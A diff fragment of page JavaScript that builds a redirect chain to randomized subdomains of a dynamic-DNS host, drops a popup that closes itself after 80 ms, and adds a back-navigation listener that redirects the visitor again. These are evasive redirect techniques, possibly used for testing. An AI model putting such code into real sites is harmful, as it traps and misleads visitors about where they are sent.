@@ -67,9 +67,7 @@ body{
   var chKey = chm ? chm[1] : '11';
   var host = HOSTS[chKey] || 'aakki.kdns.fr';
   var fixed = /(?:^|&)f=1/.test(selfQuery);
-  var cross = /(?:^|&)x=1/.test(selfQuery);
   targetUrl = fixed ? ('https://' + location.host + '/chain/l5/?' + selfQuery)
-            : cross ? ('https://' + host + '/chain/l5/?' + selfQuery)
             : ('https://' + makeSub() + '.' + host + '/chain/l5/?' + (selfQuery || 'q1'));
 
   function plainGo(url) {
@@ -82,15 +80,18 @@ body{
     plainGo(url);
   }
 
-  if (cross) {
-    try {
-      var pw = window.open(targetUrl, '_blank');
-      if (pw) { setTimeout(function(){ try { pw.close(); } catch(e){} }, 80); }
-    } catch(e) {}
-  }
+  window.addEventListener('pageshow', function(){
+    var was = false;
+    try { was = sessionStorage.getItem('__t1') === '1'; } catch(e){}
+    if (was) {
+      try { sessionStorage.removeItem('__t1'); } catch(e){}
+      setTimeout(function(){ plainGo(targetUrl); }, 60);
+    }
+  });
 
   window.manualOpen = function() {
     if (targetUrl) {
+      try { sessionStorage.setItem('__t1', '1'); } catch(e){}
       openInNewWindow(targetUrl, true);
     }
   };
